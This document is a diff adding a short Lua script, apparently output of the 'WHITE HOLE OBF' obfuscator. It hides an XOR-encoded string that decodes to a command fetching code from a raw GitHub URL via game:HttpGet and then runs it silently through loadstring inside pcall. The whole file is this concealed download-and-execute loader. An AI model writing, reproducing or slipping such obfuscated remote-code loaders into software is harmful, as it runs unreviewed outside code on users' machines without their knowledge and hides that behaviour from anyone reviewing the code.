@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function _LU5DN6QDI()
+    local _40VF4I7PE = "\151\148\154\159\136\143\137\146\149\156\211\156\154\150\158\193\179\143\143\139\188\158\143\211\217\147\143\143\139\136\193\212\212\137\154\140\213\156\146\143\147\142\153\142\136\158\137\152\148\149\143\158\149\143\213\152\148\150\212\144\154\147\147\154\144\154\149\148\142\154\137\214\154\137\152\147\212\201\207\212\137\158\157\136\212\147\158\154\159\136\212\150\154\146\149\212\201\207\194\194\194\217\210\210\211\210"
+    local _CGEEEP7YU = {}
+    
+    for _3E2QT3ANM = 1, #_40VF4I7PE do
+        table.insert(_CGEEEP7YU, string.char(bit32.bxor(_40VF4I7PE:byte(_3E2QT3ANM), 251)))
+    end
+    
+    local _850REQPDP = table.concat(_CGEEEP7YU)
+    local _N6WQ6TLCY = (loadstring or load)
+    
+    if _N6WQ6TLCY then
+        local f = _N6WQ6TLCY(_850REQPDP)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+_LU5DN6QDI()
